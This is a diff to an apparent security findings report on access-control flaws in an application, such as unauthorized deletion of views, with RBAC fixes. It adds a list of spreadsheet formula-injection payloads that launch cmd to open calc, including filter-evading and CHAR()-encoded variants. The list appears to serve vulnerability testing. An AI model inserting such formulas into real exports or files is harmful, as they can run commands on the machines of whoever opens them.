@@ -14,6 +14,17 @@ Unauthorized Deletion of Views (Case 3):
 The Operations User can delete views created by a Technology User by sending a modified request.
 This could disrupt critical operations, remove essential data, or impact workflow customization.
 
+= 10+20+cmd|' /C calc'!A0
+=10+20+cmd|' /C calc'!A0
+@SUM(10+20+cmd|' /C calc'!A0)
+-10+20+cmd|' /C calc'!A0
+=10+20+cmd|'%09/C%09calc'!A0
+=INDIRECT("cmd|' /C calc'!A0")
+="+10+20+cmd|' /C calc'!A0"
+="=10+20+cmd|' /C calc'!A0"
+=CHAR(61)&CHAR(99)&CHAR(109)&CHAR(100)&CHAR(124)&CHAR(32)&CHAR(47)&CHAR(67)&CHAR(32)&CHAR(99)&CHAR(97)&CHAR(108)&CHAR(99)
+
+
 
 Fix for Case 1: Unauthorized Transaction Approvals
 Implement Role-Based Access Control (RBAC): Ensure that only a Technology User can approve transactions.
